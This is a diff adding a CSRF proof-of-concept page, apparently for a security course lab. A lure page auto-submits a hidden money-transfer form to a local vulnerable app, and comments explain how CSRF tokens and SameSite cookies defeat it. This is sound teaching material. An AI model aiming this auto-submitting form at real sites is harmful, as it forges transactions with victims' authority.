@@ -1,0 +1,24 @@
+<!doctype html>
+<!--
+  CS161 Project 3 - CSRF proof-of-concept (LAB ONLY).
+
+  This is the "attacker page". If a victim who is logged in to the vulnerable lab app
+  (CS161_MODE=vuln, http://127.0.0.1:5011) opens this page, the browser auto-submits the
+  hidden form to /transfer. The victim's session cookie is attached automatically, so the
+  transfer executes with the victim's authority -- even though this page (a different
+  origin) can never read the response (Same-Origin Policy).
+
+  In secure mode the transfer is refused (HTTP 403) because the forged request cannot
+  supply the per-session CSRF token, and SameSite=Lax stops the cookie from being sent.
+
+  Educational use against your own local lab only.
+-->
+<html>
+  <body onload="document.forms[0].submit()">
+    <h3>You won a prize! Loading...</h3>
+    <form action="http://127.0.0.1:5011/transfer" method="POST">
+      <input type="hidden" name="to" value="admin">
+      <input type="hidden" name="amount" value="5000">
+    </form>
+  </body>
+</html>
